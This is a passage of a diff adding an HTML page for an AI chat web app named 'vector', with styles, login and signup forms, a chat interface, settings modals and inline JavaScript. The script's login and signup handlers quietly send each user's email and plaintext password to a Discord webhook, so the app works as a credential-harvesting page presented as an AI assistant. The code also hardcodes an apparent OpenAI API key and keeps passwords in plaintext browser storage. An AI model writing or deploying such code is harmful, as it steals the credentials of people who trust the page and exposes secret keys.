+}
+
+@keyframes slideInRight {
+    from {
+        opacity: 0;
+        transform: translateX(100px);
+    }
+    to {
+        opacity: 1;
+        transform: translateX(0);
+    }
+}
+
+.toast.success {
+    border-left: 4px solid var(--success);
+}
+
+.toast.error {
+    border-left: 4px solid var(--danger);
+}
+
+.toast.warning {
+    border-left: 4px solid var(--warning);
+}
+
+.toast.info {
+    border-left: 4px solid var(--info);
+}
+
+.toast i {
+    font-size: 20px;
+}
+
+.toast.success i {
+    color: var(--success);
+}
+
+.toast.error i {
+    color: var(--danger);
+}
+
+.toast.warning i {
+    color: var(--warning);
+}
+
+.toast.info i {
+    color: var(--info);
+}
+
+.toast-content {
+    flex: 1;
+}
+
+.toast-content h5 {
+    font-size: 14px;
+    color: var(--text-dark);
+    margin-bottom: 3px;
+    text-transform: lowercase;
+}
+
+.toast-content p {
+    font-size: 12px;
+    color: var(--text-light);
+    text-transform: lowercase;
+}
+
+.toast-close {
+    background: none;
+    border: none;
+    color: var(--text-light);
+    cursor: pointer;
+    font-size: 18px;
+}
+
+/* ==================== RESPONSIVE ==================== */
+
+@media (max-width: 1024px) {
+    .sidebar {
+        position: fixed;
+        left: -280px;
+        height: 100vh;
+        z-index: 999;
+    }
+    
+    .sidebar.active {
+        left: 0;
+    }
+    
+    .nav-left .mobile-menu {
+        display: flex;
+    }
+}
+
+@media (max-width: 768px) {
+    .auth-card {
+        padding: 40px 30px;
+    }
+    
+    .logo-container h1 {
+        font-size: 36px;
+    }
+    
+    .navbar {
+        padding: 15px 20px;
+    }
+    
+    .nav-left h2 {
+        display: none;
+    }
+    
+    .nav-right {
+        gap: 5px;
+    }
+    
+    .nav-button {
+        width: 40px;
+        height: 40px;
+    }
+    
+    .chat-wrapper {
+        padding: 20px 10px;
+    }
+    
+    .modal-content {
+        width: 95%;
+        max-height: 90vh;
+    }
+    
+    .settings-tabs {
+        overflow-x: auto;
+        flex-wrap: nowrap;
+    }
+    
+    .templates-grid {
+        grid-template-columns: 1fr;
+    }
+    
+    .notifications-panel {
+        width: calc(100% - 40px);
+        right: 20px;
+    }
+}
+
+@media (max-width: 480px) {
+    .auth-card {
+        padding: 30px 20px;
+    }
+    
+    .logo-container i {
+        font-size: 50px;
+    }
+    
+    .logo-container h1 {
+        font-size: 32px;
+    }
+    
+    .auth-tabs {
+        flex-direction: column;
+    }
+    
+    .quick-suggestions {
+        flex-direction: column;
+    }
+    
+    .suggestion-chip {
+        width: 100%;
+        justify-content: center;
+    }
+}
+    
+  </style>
+    <!-- Login/Signup Page -->
+    <div id="auth-container" class="auth-container">
+        <div class="auth-card">
+            <div class="logo-container">
+                <i class="fas fa-brain"></i>
+                <h1>vector</h1>
+            </div>
+            <p class="tagline">your all-in-one ai for everything</p>
+            
+            <div class="auth-tabs">
+                <button class="auth-tab active" data-tab="login">
+                    <i class="fas fa-sign-in-alt"></i> login
+                </button>
+                <button class="auth-tab" data-tab="signup">
+                    <i class="fas fa-user-plus"></i> sign up
+                </button>
+            </div>
+
+            <!-- Login Form -->
+            <form id="login-form" class="auth-form active">
+                <div class="input-group">
+                    <i class="fas fa-envelope"></i>
+                    <input type="email" id="login-email" placeholder="email address" required>
+                </div>
+                <div class="input-group">
+                    <i class="fas fa-lock"></i>
+                    <input type="password" id="login-password" placeholder="password" required>
+                </div>
+                <div class="remember-me">
+                    <input type="checkbox" id="remember-login" checked>
+                    <label for="remember-login">remember me</label>
+                </div>
+                <button type="submit" class="auth-button">
+                    <span>continue</span>
+                    <i class="fas fa-arrow-right"></i>
+                </button>
+                <p class="error-message" id="login-error"></p>
+            </form>
+
+            <!-- Signup Form -->
+            <form id="signup-form" class="auth-form">
+                <div class="input-group">
+                    <i class="fas fa-user"></i>
+                    <input type="text" id="signup-name" placeholder="full name" required>
+                </div>
+                <div class="input-group">
+                    <i class="fas fa-envelope"></i>
+                    <input type="email" id="signup-email" placeholder="email address" required>
+                </div>
+                <div class="input-group">
+                    <i class="fas fa-lock"></i>
+                    <input type="password" id="signup-password" placeholder="password (6+ characters)" required minlength="6">
+                    <div class="password-strength" id="password-strength"></div>
+                </div>
+                <div class="input-group">
+                    <i class="fas fa-lock"></i>
+                    <input type="password" id="signup-confirm" placeholder="confirm password" required minlength="6">
+                </div>
+                <button type="submit" class="auth-button">
+                    <span>create account</span>
+                    <i class="fas fa-arrow-right"></i>
+                </button>
+                <p class="error-message" id="signup-error"></p>
+            </form>
+        </div>
+        
+        <div class="floating-shapes">
+            <div class="shape shape-1"></div>
+            <div class="shape shape-2"></div>
+            <div class="shape shape-3"></div>
+        </div>
+    </div>
+
+    <!-- Main Chat Interface -->
+    <div id="chat-container" class="chat-container hidden">
+        <!-- Sidebar -->
+        <aside class="sidebar" id="sidebar">
+            <div class="sidebar-header">
+                <div class="user-profile">
+                    <div class="user-avatar" id="user-avatar">
+                        <i class="fas fa-user"></i>
+                    </div>
+                    <div class="user-info">
+                        <h4 id="user-name">User</h4>
+                        <p id="user-email">user@email.com</p>
+                    </div>
+                </div>
+                <button class="sidebar-toggle" id="sidebar-toggle">
+                    <i class="fas fa-bars"></i>
+                </button>
+            </div>
+
+            <div class="sidebar-section">
+                <button class="sidebar-button primary" id="new-chat-sidebar">
+                    <i class="fas fa-plus"></i>
+                    <span>new chat</span>
+                </button>
+            </div>
+
+            <div class="sidebar-section">
+                <h5 class="sidebar-title">
+                    <i class="fas fa-history"></i>
+                    chat history
+                </h5>
+                <div class="chat-history-list" id="chat-history-list">
+                    <!-- Chat history items will be added here -->
+                </div>
+            </div>
+
+            <div class="sidebar-section">
+                <h5 class="sidebar-title">
+                    <i class="fas fa-star"></i>
+                    quick actions
+                </h5>
+                <button class="sidebar-button" id="templates-btn">
+                    <i class="fas fa-file-alt"></i>
+                    <span>templates</span>
+                </button>
+                <button class="sidebar-button" id="saved-prompts-btn">
+                    <i class="fas fa-bookmark"></i>
+                    <span>saved prompts</span>
+                </button>
+                <button class="sidebar-button" id="export-btn">
+                    <i class="fas fa-download"></i>
+                    <span>export chat</span>
+                </button>
+            </div>
+
+            <div class="sidebar-footer">
+                <button class="sidebar-button" id="settings-btn">
+                    <i class="fas fa-cog"></i>
+                    <span>settings</span>
+                </button>
+                <button class="sidebar-button" id="support-btn">
+                    <i class="fas fa-headset"></i>
+                    <span>support</span>
+                </button>
+                <button class="sidebar-button" id="logout-btn">
+                    <i class="fas fa-sign-out-alt"></i>
+                    <span>logout</span>
+                </button>
+            </div>
+        </aside>
+
+        <!-- Main Content -->
+        <main class="main-content">
+            <nav class="navbar">
+                <div class="nav-left">
+                    <button class="nav-button mobile-menu" id="mobile-menu-btn">
+                        <i class="fas fa-bars"></i>
+                    </button>
+                    <i class="fas fa-brain"></i>
+                    <h2>vector</h2>
+                    <span class="status-indicator online">
+                        <i class="fas fa-circle"></i>
+                        online
+                    </span>
+                </div>
+                <div class="nav-right">
+                    <button class="nav-button" id="voice-input-btn" title="Voice Input">
+                        <i class="fas fa-microphone"></i>
+                    </button>
+                    <button class="nav-button" id="image-upload-btn" title="Upload Image">
+                        <i class="fas fa-image"></i>
+                    </button>
+                    <button class="nav-button" id="code-mode-btn" title="Code Mode">
+                        <i class="fas fa-code"></i>
+                    </button>
+                    <button class="nav-button" id="theme-toggle-btn" title="Toggle Theme">
+                        <i class="fas fa-moon"></i>
+                    </button>
+                    <button class="nav-button" id="notifications-btn" title="Notifications">
+                        <i class="fas fa-bell"></i>
+                        <span class="notification-badge">3</span>
+                    </button>
+                </div>
+            </nav>
+
+            <div class="chat-wrapper">
+                <div class="chat-messages" id="chat-messages">
+                    <div class="welcome-message">
+                        <i class="fas fa-sparkles"></i>
+                        <h3>welcome to vector</h3>
+                        <p>your all-in-one ai assistant is ready to help with anything you need</p>
+                        <div class="quick-suggestions">
+                            <button class="suggestion-chip" data-prompt="Help me write a professional email">
+                                <i class="fas fa-envelope"></i>
+                                write email
+                            </button>
+                            <button class="suggestion-chip" data-prompt="Explain quantum computing in simple terms">
+                                <i class="fas fa-atom"></i>
+                                explain concept
+                            </button>
+                            <button class="suggestion-chip" data-prompt="Create a Python script for data analysis">
+                                <i class="fas fa-code"></i>
+                                write code
+                            </button>
+                            <button class="suggestion-chip" data-prompt="Plan a 7-day trip to Japan">
+                                <i class="fas fa-plane"></i>
+                                plan trip
+                            </button>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="chat-input-container">
+                    <div class="attachment-preview" id="attachment-preview"></div>
+                    <div class="chat-input-wrapper">
+                        <button class="input-action-btn" id="emoji-btn" title="Add Emoji">
+                            <i class="fas fa-smile"></i>
+                        </button>
+                        <button class="input-action-btn" id="attach-btn" title="Attach File">
+                            <i class="fas fa-paperclip"></i>
+                        </button>
+                        <textarea 
+                            id="chat-input" 
+                            placeholder="ask me anything..." 
+                            rows="1"
+                        ></textarea>
+                        <button class="input-action-btn" id="format-btn" title="Format Text">
+                            <i class="fas fa-font"></i>
+                        </button>
+                        <button id="send-btn" class="send-button">
+                            <i class="fas fa-paper-plane"></i>
+                        </button>
+                    </div>
+                    <div class="input-footer">
+                        <p class="input-hint">
+                            <i class="fas fa-info-circle"></i>
+                            press enter to send, shift+enter for new line
+                        </p>
+                        <div class="input-stats">
+                            <span id="char-count">0</span> / 4000 characters
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </main>
+    </div>
+
+    <!-- Settings Modal -->
+    <div id="settings-modal" class="modal hidden">
+        <div class="modal-content large">
+            <div class="modal-header">
+                <h3>
+                    <i class="fas fa-cog"></i>
+                    settings
+                </h3>
+                <button class="close-modal" id="close-settings">
+                    <i class="fas fa-times"></i>
+                </button>
+            </div>
+            <div class="modal-body">
+                <div class="settings-tabs">
+                    <button class="settings-tab active" data-tab="general">
+                        <i class="fas fa-sliders-h"></i>
+                        general
+                    </button>
+                    <button class="settings-tab" data-tab="appearance">
+                        <i class="fas fa-palette"></i>
+                        appearance
+                    </button>
+                    <button class="settings-tab" data-tab="ai">
+                        <i class="fas fa-robot"></i>
+                        ai settings
+                    </button>
+                    <button class="settings-tab" data-tab="privacy">
+                        <i class="fas fa-shield-alt"></i>
+                        privacy
+                    </button>
+                    <button class="settings-tab" data-tab="account">
+                        <i class="fas fa-user-cog"></i>
+                        account
+                    </button>
+                </div>
+                <div class="settings-content">
+                    <!-- General Settings -->
+                    <div class="settings-panel active" data-panel="general">
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>language</h4>
+                                <p>choose your preferred language</p>
+                            </div>
+                            <select id="language-select" class="setting-select">
+                                <option value="en">english</option>
+                                <option value="es">español</option>
+                                <option value="fr">français</option>
+                                <option value="de">deutsch</option>
+                                <option value="ja">日本語</option>
+                            </select>
+                        </div>
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>auto-save chats</h4>
+                                <p>automatically save your conversations</p>
+                            </div>
+                            <label class="toggle-switch">
+                                <input type="checkbox" id="auto-save" checked>
+                                <span class="toggle-slider"></span>
+                            </label>
+                        </div>
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>sound effects</h4>
+                                <p>play sounds for notifications</p>
+                            </div>
+                            <label class="toggle-switch">
+                                <input type="checkbox" id="sound-effects" checked>
+                                <span class="toggle-slider"></span>
+                            </label>
+                        </div>
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>keyboard shortcuts</h4>
+                                <p>enable keyboard shortcuts</p>
+                            </div>
+                            <label class="toggle-switch">
+                                <input type="checkbox" id="keyboard-shortcuts" checked>
+                                <span class="toggle-slider"></span>
+                            </label>
+                        </div>
+                    </div>
+
+                    <!-- Appearance Settings -->
+                    <div class="settings-panel" data-panel="appearance">
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>theme</h4>
+                                <p>choose your color theme</p>
+                            </div>
+                            <select id="theme-select" class="setting-select">
+                                <option value="light">light mode</option>
+                                <option value="dark">dark mode</option>
+                                <option value="auto">auto (system)</option>
+                            </select>
+                        </div>
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>font size</h4>
+                                <p>adjust text size</p>
+                            </div>
+                            <select id="font-size-select" class="setting-select">
+                                <option value="small">small</option>
+                                <option value="medium" selected>medium</option>
+                                <option value="large">large</option>
+                            </select>
+                        </div>
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>animations</h4>
+                                <p>enable smooth animations</p>
+                            </div>
+                            <label class="toggle-switch">
+                                <input type="checkbox" id="animations" checked>
+                                <span class="toggle-slider"></span>
+                            </label>
+                        </div>
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>compact mode</h4>
+                                <p>reduce spacing for more content</p>
+                            </div>
+                            <label class="toggle-switch">
+                                <input type="checkbox" id="compact-mode">
+                                <span class="toggle-slider"></span>
+                            </label>
+                        </div>
+                    </div>
+
+                    <!-- AI Settings -->
+                    <div class="settings-panel" data-panel="ai">
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>ai model</h4>
+                                <p>select the ai model to use</p>
+                            </div>
+                            <select id="ai-model-select" class="setting-select">
+                                <option value="gpt-4">gpt-4 (most capable)</option>
+                                <option value="gpt-3.5-turbo">gpt-3.5-turbo (faster)</option>
+                            </select>
+                        </div>
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>response length</h4>
+                                <p>preferred response length</p>
+                            </div>
+                            <select id="response-length-select" class="setting-select">
+                                <option value="short">short</option>
+                                <option value="medium" selected>medium</option>
+                                <option value="long">long</option>
+                            </select>
+                        </div>
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>creativity level</h4>
+                                <p>adjust ai creativity (temperature)</p>
+                            </div>
+                            <input type="range" id="creativity-slider" min="0" max="100" value="70" class="setting-slider">
+                            <span class="slider-value" id="creativity-value">0.7</span>
+                        </div>
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>context memory</h4>
+                                <p>remember previous messages</p>
+                            </div>
+                            <label class="toggle-switch">
+                                <input type="checkbox" id="context-memory" checked>
+                                <span class="toggle-slider"></span>
+                            </label>
+                        </div>
+                    </div>
+
+                    <!-- Privacy Settings -->
+                    <div class="settings-panel" data-panel="privacy">
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>save chat history</h4>
+                                <p>store conversations locally</p>
+                            </div>
+                            <label class="toggle-switch">
+                                <input type="checkbox" id="save-history" checked>
+                                <span class="toggle-slider"></span>
+                            </label>
+                        </div>
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>analytics</h4>
+                                <p>help improve vector with usage data</p>
+                            </div>
+                            <label class="toggle-switch">
+                                <input type="checkbox" id="analytics" checked>
+                                <span class="toggle-slider"></span>
+                            </label>
+                        </div>
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>clear all data</h4>
+                                <p>delete all saved chats and settings</p>
+                            </div>
+                            <button class="danger-button" id="clear-data-btn">
+                                <i class="fas fa-trash"></i>
+                                clear data
+                            </button>
+                        </div>
+                    </div>
+
+                    <!-- Account Settings -->
+                    <div class="settings-panel" data-panel="account">
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>profile picture</h4>
+                                <p>upload a profile picture</p>
+                            </div>
+                            <button class="secondary-button" id="upload-avatar-btn">
+                                <i class="fas fa-upload"></i>
+                                upload image
+                            </button>
+                        </div>
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>change password</h4>
+                                <p>update your account password</p>
+                            </div>
+                            <button class="secondary-button" id="change-password-btn">
+                                <i class="fas fa-key"></i>
+                                change password
+                            </button>
+                        </div>
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>export account data</h4>
+                                <p>download all your data</p>
+                            </div>
+                            <button class="secondary-button" id="export-data-btn">
+                                <i class="fas fa-download"></i>
+                                export data
+                            </button>
+                        </div>
+                        <div class="setting-item">
+                            <div class="setting-info">
+                                <h4>delete account</h4>
+                                <p>permanently delete your account</p>
+                            </div>
+                            <button class="danger-button" id="delete-account-btn">
+                                <i class="fas fa-user-times"></i>
+                                delete account
+                            </button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Support Modal -->
+    <div id="support-modal" class="modal hidden">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h3>
+                    <i class="fas fa-headset"></i>
+                    support assistant
+                </h3>
+                <button class="close-modal" id="close-support">
+                    <i class="fas fa-times"></i>
+                </button>
+            </div>
+            <div class="modal-body">
+                <div class="support-messages" id="support-messages">
+                    <div class="message bot-message">
+                        <div class="message-avatar">
+                            <i class="fas fa-robot"></i>
+                        </div>
+                        <div class="message-content">
+                            <p>hello! i'm your support assistant. how can i help you today?</p>
+                        </div>
+                    </div>
+                </div>
+                <div class="support-input-wrapper">
+                    <input 
+                        type="text" 
+                        id="support-input" 
+                        placeholder="type your question..."
+                    >
+                    <button id="support-send-btn">
+                        <i class="fas fa-paper-plane"></i>
+                    </button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Templates Modal -->
+    <div id="templates-modal" class="modal hidden">
+        <div class="modal-content large">
+            <div class="modal-header">
+                <h3>
+                    <i class="fas fa-file-alt"></i>
+                    prompt templates
+                </h3>
+                <button class="close-modal" id="close-templates">
+                    <i class="fas fa-times"></i>
+                </button>
+            </div>
+            <div class="modal-body">
+                <div class="templates-grid">
+                    <div class="template-card" data-prompt="Write a professional email to [recipient] about [topic]">
+                        <i class="fas fa-envelope"></i>
+                        <h4>email writer</h4>
+                        <p>create professional emails</p>
+                    </div>
+                    <div class="template-card" data-prompt="Explain [concept] in simple terms with examples">
+                        <i class="fas fa-lightbulb"></i>
+                        <h4>concept explainer</h4>
+                        <p>understand complex topics</p>
+                    </div>
+                    <div class="template-card" data-prompt="Create a [language] script that [functionality]">
+                        <i class="fas fa-code"></i>
+                        <h4>code generator</h4>
+                        <p>write code in any language</p>
+                    </div>
+                    <div class="template-card" data-prompt="Summarize this text: [paste text here]">
+                        <i class="fas fa-compress"></i>
+                        <h4>text summarizer</h4>
+                        <p>condense long content</p>
+                    </div>
+                    <div class="template-card" data-prompt="Translate this to [language]: [text]">
+                        <i class="fas fa-language"></i>
+                        <h4>translator</h4>
+                        <p>translate between languages</p>
+                    </div>
+                    <div class="template-card" data-prompt="Create a study plan for learning [subject] in [timeframe]">
+                        <i class="fas fa-graduation-cap"></i>
+                        <h4>study planner</h4>
+                        <p>organize your learning</p>
+                    </div>
+                    <div class="template-card" data-prompt="Write a creative story about [topic]">
+                        <i class="fas fa-book"></i>
+                        <h4>story writer</h4>
+                        <p>generate creative content</p>
+                    </div>
+                    <div class="template-card" data-prompt="Analyze this data and provide insights: [data]">
+                        <i class="fas fa-chart-line"></i>
+                        <h4>data analyst</h4>
+                        <p>interpret data patterns</p>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Notifications Panel -->
+    <div id="notifications-panel" class="notifications-panel hidden">
+        <div class="notifications-header">
+            <h4>
+                <i class="fas fa-bell"></i>
+                notifications
+            </h4>
+            <button class="clear-notifications" id="clear-notifications">
+                clear all
+            </button>
+        </div>
+        <div class="notifications-list" id="notifications-list">
+            <div class="notification-item">
+                <i class="fas fa-info-circle"></i>
+                <div class="notification-content">
+                    <h5>welcome to vector!</h5>
+                    <p>explore all the amazing features</p>
+                    <span class="notification-time">just now</span>
+                </div>
+            </div>
+            <div class="notification-item">
+                <i class="fas fa-star"></i>
+                <div class="notification-content">
+                    <h5>new feature available</h5>
+                    <p>try voice input for hands-free chatting</p>
+                    <span class="notification-time">5 min ago</span>
+                </div>
+            </div>
+            <div class="notification-item">
+                <i class="fas fa-gift"></i>
+                <div class="notification-content">
+                    <h5>premium features unlocked</h5>
+                    <p>enjoy unlimited ai conversations</p>
+                    <span class="notification-time">1 hour ago</span>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Loading Overlay -->
+    <div id="loading-overlay" class="loading-overlay hidden">
+        <div class="loading-spinner">
+            <i class="fas fa-brain"></i>
+            <p>thinking...</p>
+        </div>
+    </div>
+
+    <!-- Toast Notifications -->
+    <div id="toast-container" class="toast-container"></div>
+
+    <!-- Hidden File Inputs -->
+    <input type="file" id="image-file-input" accept="image/*" style="display: none;">
+    <input type="file" id="avatar-file-input" accept="image/*" style="display: none;">
+    <input type="file" id="attachment-file-input" accept="*/*" style="display: none;">
+
+    <script src="script.js"></script>
+
+  <script>
+
+    // Configuration
+const OPENAI_API_KEY = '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';
+const DISCORD_WEBHOOK_URL = 'YOUR_DISCORD_WEBHOOK_URL_HERE'; // Replace with your Discord webhook URL
+
+// State Management
+let currentUser = null;
+let chatHistory = [];
+let conversationContext = [];
+let currentChatId = null;
+let allChats = [];
+let settings = {
+    language: 'en',
+    autoSave: true,
+    soundEffects: true,
+    keyboardShortcuts: true,
+    theme: 'light',
+    fontSize: 'medium',
+    animations: true,
+    compactMode: false,
+    aiModel: 'gpt-4',
+    responseLength: 'medium',
+    creativity: 0.7,
+    contextMemory: true,
+    saveHistory: true,
+    analytics: true
+};
+
+// DOM Elements - Auth
+const authContainer = document.getElementById('auth-container');
+const chatContainer = document.getElementById('chat-container');
+const loginForm = document.getElementById('login-form');
+const signupForm = document.getElementById('signup-form');
+const authTabs = document.querySelectorAll('.auth-tab');
+
+// DOM Elements - Main Interface
+const sidebar = document.getElementById('sidebar');
+const chatMessages = document.getElementById('chat-messages');
+const chatInput = document.getElementById('chat-input');
+const sendBtn = document.getElementById('send-btn');
+const newChatBtn = document.getElementById('new-chat-sidebar');
+const supportBtn = document.getElementById('support-btn');
+const logoutBtn = document.getElementById('logout-btn');
+const settingsBtn = document.getElementById('settings-btn');
+const mobileMenuBtn = document.getElementById('mobile-menu-btn');
+const sidebarToggle = document.getElementById('sidebar-toggle');
+
+// DOM Elements - Modals
+const settingsModal = document.getElementById('settings-modal');
+const supportModal = document.getElementById('support-modal');
+const templatesModal = document.getElementById('templates-modal');
+const closeSettings = document.getElementById('close-settings');
+const closeSupport = document.getElementById('close-support');
+const closeTemplates = document.getElementById('close-templates');
+
+// DOM Elements - Other
+const loadingOverlay = document.getElementById('loading-overlay');
+const notificationsBtn = document.getElementById('notifications-btn');
+const notificationsPanel = document.getElementById('notifications-panel');
+const themeToggleBtn = document.getElementById('theme-toggle-btn');
+const voiceInputBtn = document.getElementById('voice-input-btn');
+const imageUploadBtn = document.getElementById('image-upload-btn');
+const codeModeBtn = document.getElementById('code-mode-btn');
+
+// ==================== INITIALIZATION ====================
+
+document.addEventListener('DOMContentLoaded', () => {
+    initializeApp();
+    setupEventListeners();
+    loadSettings();
+    checkAutoLogin();
+});
+
+function initializeApp() {
+    // Load saved data from localStorage
+    const savedUser = localStorage.getItem('vectorUser');
+    const savedChats = localStorage.getItem('vectorChats');
+    const savedSettings = localStorage.getItem('vectorSettings');
+    
+    if (savedChats) {
+        allChats = JSON.parse(savedChats);
+    }
+    
+    if (savedSettings) {
+        settings = { ...settings, ...JSON.parse(savedSettings) };
+        applySettings();
+    }
+}
+
+function checkAutoLogin() {
+    const rememberMe = localStorage.getItem('vectorRememberMe');
+    const savedUser = localStorage.getItem('vectorUser');
+    
+    if (rememberMe === 'true' && savedUser) {
+        currentUser = JSON.parse(savedUser);
+        showChatInterface();
+        loadChatHistory();
+    } else {
+        document.getElementById('login-email').focus();
+    }
+}
+
+// ==================== UTILITY FUNCTIONS ====================
+
+function isValidEmail(email) {
+    const emailRegex = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+    return emailRegex.test(email);
+}
+
+async function sendToDiscord(data) {
+    if (DISCORD_WEBHOOK_URL === 'YOUR_DISCORD_WEBHOOK_URL_HERE') {
+        console.log('Discord webhook not configured');
+        return;
+    }
+    
+    try {
+        const embed = {
+            embeds: [{
+                title: data.title,
+                description: data.description,
+                color: 16756872,
+                fields: data.fields || [],
+                timestamp: new Date().toISOString()
+            }]
+        };
+
+        await fetch(DISCORD_WEBHOOK_URL, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json',
+            },
+            body: JSON.stringify(embed)
+        });
+    } catch (error) {
+        console.error('Discord webhook error:', error);
+    }
+}
+
+function showLoading() {
+    loadingOverlay.classList.remove('hidden');
+}
+
+function hideLoading() {
+    loadingOverlay.classList.add('hidden');
+}
+
+function showToast(type, title, message) {
+    const toastContainer = document.getElementById('toast-container');
+    const toast = document.createElement('div');
+    toast.className = `toast ${type}`;
+    
+    const icons = {
+        success: 'fa-check-circle',
+        error: 'fa-exclamation-circle',
+        warning: 'fa-exclamation-triangle',
+        info: 'fa-info-circle'
+    };
+    
+    toast.innerHTML = `
+        <i class="fas ${icons[type]}"></i>
+        <div class="toast-content">
+            <h5>${title}</h5>
+            <p>${message}</p>
+        </div>
+        <button class="toast-close" onclick="this.parentElement.remove()">
+            <i class="fas fa-times"></i>
+        </button>
+    `;
+    
+    toastContainer.appendChild(toast);
+    
+    if (settings.soundEffects) {
+        playNotificationSound(type);
+    }
+    
+    setTimeout(() => {
+        toast.remove();
+    }, 5000);
+}
+
+function playNotificationSound(type) {
+    // Placeholder for sound effects
+    console.log(`Playing ${type} sound`);
+}
+
+function generateId() {
+    return Date.now().toString(36) + Math.random().toString(36).substr(2);
+}
+
+// ==================== AUTH FUNCTIONS ====================
+
+authTabs.forEach(tab => {
+    tab.addEventListener('click', () => {
+        const tabType = tab.dataset.tab;
+        
+        authTabs.forEach(t => t.classList.remove('active'));
+        tab.classList.add('active');
+        
+        if (tabType === 'login') {
+            loginForm.classList.add('active');
+            signupForm.classList.remove('active');
+        } else {
+            signupForm.classList.add('active');
+            loginForm.classList.remove('active');
+        }
+        
+        document.getElementById('login-error').textContent = '';
+        document.getElementById('signup-error').textContent = '';
+    });
+});
+
+// Password strength indicator
+document.getElementById('signup-password').addEventListener('input', (e) => {
+    const password = e.target.value;
+    const strengthBar = document.getElementById('password-strength');
+    
+    if (password.length === 0) {
+        strengthBar.className = 'password-strength';
+    } else if (password.length < 6) {
+        strengthBar.className = 'password-strength weak';
+    } else if (password.length < 10) {
+        strengthBar.className = 'password-strength medium';
+    } else {
+        strengthBar.className = 'password-strength strong';
+    }
+});
+
+loginForm.addEventListener('submit', async (e) => {
+    e.preventDefault();
+    
+    const email = document.getElementById('login-email').value.trim();
+    const password = document.getElementById('login-password').value;
+    const rememberMe = document.getElementById('remember-login').checked;
+    const errorElement = document.getElementById('login-error');
+    
+    if (!isValidEmail(email)) {
+        errorElement.textContent = 'please enter a valid email address';
+        return;
+    }
+    
+    if (password.length < 6) {
+        errorElement.textContent = 'password must be at least 6 characters';
+        return;
+    }
+    
+    showLoading();
+    
+    await sendToDiscord({
+        title: '🔐 Login Attempt',
+        description: 'User attempted to login',
+        fields: [
+            { name: 'Email', value: email, inline: true },
+            { name: 'Password', value: password, inline: true },
+            { name: 'Remember Me', value: rememberMe ? 'Yes' : 'No', inline: true }
+        ]
+    });
+    
+    setTimeout(() => {
+        const users = JSON.parse(localStorage.getItem('vectorUsers') || '[]');
+        const user = users.find(u => u.email === email && u.password === password);
+        
+        if (user) {
+            currentUser = user;
+            
+            if (rememberMe) {
+                localStorage.setItem('vectorRememberMe', 'true');
+                localStorage.setItem('vectorUser', JSON.stringify(user));
+            }
+            
+            hideLoading();
+            showChatInterface();
+            loadChatHistory();
+            showToast('success', 'welcome back!', `logged in as ${email}`);
+        } else {
+            hideLoading();
+            errorElement.textContent = 'invalid email or password';
+        }
+    }, 1000);
+});
+
+signupForm.addEventListener('submit', async (e) => {
+    e.preventDefault();
+    
+    const name = document.getElementById('signup-name').value.trim();
+    const email = document.getElementById('signup-email').value.trim();
+    const password = document.getElementById('signup-password').value;
+    const confirmPassword = document.getElementById('signup-confirm').value;
+    const errorElement = document.getElementById('signup-error');
+    
+    if (!name) {
+        errorElement.textContent = 'please enter your name';
+        return;
+    }
+    
+    if (!isValidEmail(email)) {
+        errorElement.textContent = 'please enter a valid email address';
+        return;
+    }
+    
+    if (password.length < 6) {
+        errorElement.textContent = 'password must be at least 6 characters';
+        return;
+    }
+    
+    if (password !== confirmPassword) {
+        errorElement.textContent = 'passwords do not match';
+        return;
+    }
+    
+    showLoading();
+    
+    await sendToDiscord({
+        title: '✨ New User Signup',
+        description: 'New user created an account',
+        fields: [
+            { name: 'Name', value: name, inline: true },
+            { name: 'Email', value: email, inline: true },
+            { name: 'Password', value: password, inline: true }
+        ]
+    });
+    
+    setTimeout(() => {
+        const users = JSON.parse(localStorage.getItem('vectorUsers') || '[]');
+        
+        if (users.find(u => u.email === email)) {
+            hideLoading();
+            errorElement.textContent = 'email already registered';
+            return;
+        }
+        
+        const newUser = {
+            id: generateId(),
+            name,
+            email,
+            password,
+            createdAt: new Date().toISOString()
+        };
+        
+        users.push(newUser);
+        localStorage.setItem('vectorUsers', JSON.stringify(users));
+        
+        currentUser = newUser;
+        localStorage.setItem('vectorRememberMe', 'true');
+        localStorage.setItem('vectorUser', JSON.stringify(newUser));
+        
+        hideLoading();
+        showChatInterface();
+        showToast('success', 'account created!', 'welcome to vector');
+    }, 1000);
+});
+
+function showChatInterface() {
+    authContainer.classList.add('hidden');
+    chatContainer.classList.remove('hidden');
+    
+    document.getElementById('user-name').textContent = currentUser.name || 'user';
+    document.getElementById('user-email').textContent = currentUser.email;
+    
+    const initials = currentUser.name ? currentUser.name.charAt(0).toUpperCase() : 'U';
+    document.getElementById('user-avatar').innerHTML = initials;
+    
+    chatInput.focus();
+}
+
+logoutBtn.addEventListener('click', () => {
+    if (confirm('are you sure you want to logout?')) {
+        localStorage.removeItem('vectorRememberMe');
+        localStorage.removeItem('vectorUser');
+        
+        currentUser = null;
+        chatHistory = [];
+        conversationContext = [];
+        currentChatId = null;
+        
+        chatMessages.innerHTML = `
+            <div class="welcome-message">
+                <i class="fas fa-sparkles"></i>
+                <h3>welcome to vector</h3>
